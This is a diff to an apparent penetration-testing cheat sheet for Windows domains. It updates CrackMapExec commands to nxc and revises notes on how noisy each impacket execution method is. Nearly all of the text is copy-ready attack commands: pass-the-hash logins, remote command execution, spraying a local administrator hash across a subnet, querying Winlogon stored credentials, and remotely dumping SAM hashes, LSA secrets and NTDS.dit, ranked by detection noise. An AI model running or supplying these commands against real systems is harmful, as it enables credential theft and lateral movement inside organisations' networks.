@@ -20,23 +20,23 @@
 
 ```bash
 # Test access
-crackmapexec smb <target> -u user -p pass                       # login test
-crackmapexec smb <target> -u user -H :NTLMHASH                  # pass-the-hash
-crackmapexec smb <target> -u <user> -p <pass> -x "whoami"       # command execution
-crackmapexec smb <subnet>/24 -u <user> -p <pass> --local-auth   # spray with local creds
+nxc smb <target> -u user -p pass                       # login test
+nxc smb <target> -u user -H :NTLMHASH                  # pass-the-hash
+nxc smb <target> -u <user> -p <pass> -x "whoami"       # command execution
+nxc smb <subnet>/24 -u <user> -p <pass> --local-auth   # spray with local creds
 
 # Command execution variants (quietest to loudest)
-impacket-wmiexec domain/user:pass@<target>            # WMI — no service/file created; medium noise
-impacket-smbexec domain/user:pass@<target>            # SMB named pipe exec; lower noise
-impacket-atexec domain/user:pass@<target> "cmd"       # scheduled task (auto-deleted)
-impacket-psexec domain/user:pass@<target>             # SYSTEM via service creation (loud)
+impacket-wmiexec domain/user:pass@<target>            # WMI — no service created, temp output file only
+impacket-atexec domain/user:pass@<target> "cmd"       # scheduled task created/deleted per command (4698/4699)
+impacket-smbexec domain/user:pass@<target>            # service created/deleted per command (7045/4697), bat + output file
+impacket-psexec domain/user:pass@<target>             # uploads service binary, SYSTEM via service creation (loud)
 
 # Pass-the-hash
 impacket-wmiexec -hashes :NTLM domain/user@<target>
 impacket-psexec -hashes :NTLM domain/user@<target>
 
 # Spray local admin hash across subnet
-crackmapexec smb <subnet>/24 -u Administrator -H :NTLM --local-auth
+nxc smb <subnet>/24 -u Administrator -H :NTLM --local-auth
 ```
 
 ---
@@ -186,10 +186,10 @@ reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v Defaul
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultUserName
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v DefaultDomainName
 
-# CrackMapExec — remote credential dump (SAM, LSA, NTDS)
-crackmapexec smb <target> -u admin -p pass --sam       # local SAM hashes
-crackmapexec smb <target> -u admin -p pass --lsa       # LSA secrets (includes DefaultPassword)
-crackmapexec smb <dc_ip> -u admin -p pass --ntds       # NTDS.dit (DA required)
+# nxc — remote credential dump (SAM, LSA, NTDS)
+nxc smb <target> -u admin -p pass --sam       # local SAM hashes
+nxc smb <target> -u admin -p pass --lsa       # LSA secrets (includes DefaultPassword)
+nxc smb <dc_ip> -u admin -p pass --ntds       # NTDS.dit (DA required)
 ```
 
 ---
